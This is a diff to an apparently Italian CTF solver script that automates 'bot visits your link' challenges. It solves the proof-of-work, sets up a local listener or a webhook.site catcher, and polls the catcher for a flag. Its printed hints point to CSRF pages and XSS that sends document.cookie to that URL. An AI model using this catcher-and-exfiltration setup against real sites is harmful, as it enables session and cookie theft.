@@ -822,12 +822,88 @@ def _pow_scheme(form, pf):
     return None
 
 
+def _is_private(ip):
+    return bool(ip and (ip.startswith("10.") or ip.startswith("192.168.")
+                or ip.startswith("127.") or re.match(r'172\.(1[6-9]|2\d|3[01])\.', ip)))
+
+
+def _same_network(host):
+    """Euristica: challenge e mio PC sulla stessa LAN? Risolve l'IP della challenge e
+    l'IP di uscita del mio SO verso di essa; True se entrambi privati e stesso /24 ->
+    posso usare un listener locale. -> (same, mio_ip, ip_challenge).
+    ponytail: confronto /24; affina solo se servono subnet piu' larghe."""
+    try:
+        chall = socket.gethostbyname(host)
+    except Exception:
+        return False, "", ""
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect((chall, 80))
+        mine = s.getsockname()[0]
+        s.close()
+    except Exception:
+        mine = ""
+    same = (_is_private(chall) and _is_private(mine)
+            and chall.rsplit(".", 1)[0] == mine.rsplit(".", 1)[0])
+    return same, mine, chall
+
+
+def _webhook_new():
+    """Crea un token su webhook.site (request-catcher PUBBLICO, servizio di terzi).
+    -> (uuid, url) o (None, None)."""
+    try:
+        _, _, bb, _ = http("https://webhook.site/token", data=b"{}",
+                           headers={"Content-Type": "application/json"}, note="webhook: crea token")
+        uuid = json.loads(bb).get("uuid")
+        return (uuid, f"https://webhook.site/{uuid}") if uuid else (None, None)
+    except Exception:
+        return None, None
+
+
+def _webhook_hits(uuid):
+    """Richieste catturate dal webhook, come testo (query+header+body) per cercarci la flag."""
+    try:
+        _, _, bb, _ = http(f"https://webhook.site/token/{uuid}/requests?sorting=newest",
+                           note="webhook: poll")
+        return [json.dumps(r) for r in json.loads(bb).get("data", [])]
+    except Exception:
+        return []
+
+
+def _local_catcher(port=8000):
+    """Server HTTP in un thread che logga ogni richiesta del bot. -> (hits, stop_fn)."""
+    import http.server
+    hits = []
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def _grab(self):
+            n = int(self.headers.get("Content-Length") or 0)
+            body = self.rfile.read(n).decode("utf-8", "replace") if n else ""
+            hits.append(f"{self.command} {self.path} | {dict(self.headers)} | {body}")
+
+        def do_GET(self):
+            self._grab()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html")
+            self.end_headers()
+            self.wfile.write(b"ok")
+        do_POST = do_GET
+
+        def log_message(self, *a):
+            pass
+
+    srv = http.server.HTTPServer(("0.0.0.0", port), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return hits, srv.shutdown
+
+
 def t_oob(site=None, myurl=None):
-    """OOB automatizzato (bot visita un tuo URL, dietro POW): registra/accede, trova il
-    form con campo pow+url, CAPISCE lo schema POW, lo risolve dal vivo e invia il TUO
-    url. Il bot poi apre il tuo listener: la flag arriva li' (log/cookie/CSRF/XSS)."""
+    """OOB automatizzato (un bot visita un tuo URL, dietro POW). Registra/accede, trova
+    il form pow+url, CAPISCE e risolve la POW dal vivo, sceglie DA SOLO dove far arrivare
+    il bot (listener locale se sei sulla stessa rete della challenge, altrimenti
+    webhook.site), invia l'URL e ASPETTA il bot estraendo la flag dalle sue richieste.
+    Passa un tuo URL/tunnel come 2o argomento per forzarlo."""
     site = site or ask("URL del sito (col form 'manda un link'): ")
-    myurl = myurl or ask("Il TUO url raggiungibile dal bot (es. http://1.2.3.4:8000/x): ")
     if not site:
         return
     if not re.match(r'^https?://', site):
@@ -847,12 +923,56 @@ def t_oob(site=None, myurl=None):
         print("[-] schema POW non riconosciuto: usa lo snippet manuale (pista logica/gate).")
         return
     urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
-    tok, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
-    print(f"[+] POW ok (schema={scheme}, prefix={tok}, nonce={n}); inviato url={myurl}")
-    print(f"    risposta server: {_logic_signal(bb) or 'inviato'}")
-    print("    ora tieni aperto il listener e aspetta il bot:")
-    print("      python3 -m http.server 8000      # sul TUO host (poi esponilo: IP lab / tunnel)")
-    print("    quando il bot apre il link -> dai log ricavi cookie/flag, o scatta la CSRF/XSS.")
+
+    # scegli DA SOLO dove far arrivare il bot, se non me l'hai dato tu
+    hits, stop, uuid = None, None, None
+    if not myurl:
+        host = urllib.parse.urlsplit(site).netloc.split(":")[0]
+        same, mine, chall = _same_network(host)
+        if same:
+            try:
+                hits, stop = _local_catcher(8000)
+                myurl = f"http://{mine}:8000/flag"
+                print(f"[i] stessa rete (challenge {chall}, tu {mine}): listener locale -> {myurl}")
+            except Exception as e:
+                print(f"[-] non riesco ad aprire la porta 8000 ({e}); uso webhook.site")
+        if not myurl:
+            uuid, myurl = _webhook_new()
+            if not myurl:
+                print("[-] webhook.site non raggiungibile. Passa un tuo URL/tunnel:"
+                      "  ./solver oob <sito> <tuo-url>")
+                return
+            print(f"[i] challenge pubblica: uso webhook.site -> {myurl}")
+            print(f"    (le richieste del bot le vedi anche su  https://webhook.site/#!/{uuid})")
+
+    _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
+    print(f"[+] POW ok (schema={scheme}); inviato url={myurl} -> {_logic_signal(bb) or 'inviato'}")
+    print("[*] aspetto il bot (max ~90s)...")
+    flag, seen = "", 0
+    for _ in range(30):
+        time.sleep(3)
+        blobs = list(hits) if hits is not None else _webhook_hits(uuid)
+        for b in blobs:
+            mm = FLAG_RE.search(b or "")
+            if mm:
+                flag = mm.group(0)
+                break
+        if len(blobs) > seen:
+            seen = len(blobs)
+            print(f"    il bot e' passato ({seen} richieste ricevute)")
+        if flag:
+            break
+    if stop:
+        stop()
+    if flag:
+        print(f"\n[+] FLAG: {flag}")
+        return
+    print("\n[-] il bot e' passato ma nelle sue richieste non c'era la flag."
+          if seen else "\n[-] nessuna richiesta dal bot (URL non raggiungibile?).")
+    print("    serve un PAYLOAD attivo, non solo il catch:")
+    print("     - CSRF: la pagina al tuo URL auto-invia il form sensibile (admin->te); poi")
+    print("       ricontrolla il TUO account/saldo per la flag.")
+    print("     - XSS (se stored nella challenge): JS che manda document.cookie al tuo URL.")
 
 
 def attack_inject(inv, got):
@@ -3701,7 +3821,7 @@ HINTS = {
     "redir": "ti rimbalza con 3xx: vedi ogni hop e cosa c'e' nel mezzo",
     "brute": "login o PIN: prova una lista / tutti i PIN",
     "race": "la stessa azione ripetuta in parallelo (race condition)",
-    "oob": "challenge 'bot visita il tuo link': risolve la POW e invia il tuo URL, poi aspetti il bot sul tuo listener",
+    "oob": "challenge 'bot visita il tuo link': risolve la POW, sceglie da solo dove far arrivare il bot (listener locale se stessa rete, altrimenti webhook.site), invia l'URL e aspetta la flag",
     "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
     "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
     "audit": "fotografa la sicurezza del sistema (SUID, sudo, porte, docker...) senza toccare nulla",
@@ -3786,7 +3906,7 @@ def usage():
     print("     ./solver es [n]          genera lo script di consegna dell'esercizio n (lista se senza n)")
     print("     ./solver audit           audit read-only del sistema (SUID, sudo, porte, docker...)")
     print("     ./solver scenari [n]     genera lo script-base guidato di uno scenario non coperto")
-    print("     ./solver oob <sito> <tuo-url>   bot-visita-link: risolve la POW e invia il tuo URL")
+    print("     ./solver oob <sito> [tuo-url]   bot-visita-link: POW + webhook/listener auto + attesa flag")
     print("     ./solver <tool> [url]    un tool singolo")
     for cat, names in GROUPS:
         print(f"\n {cat}")
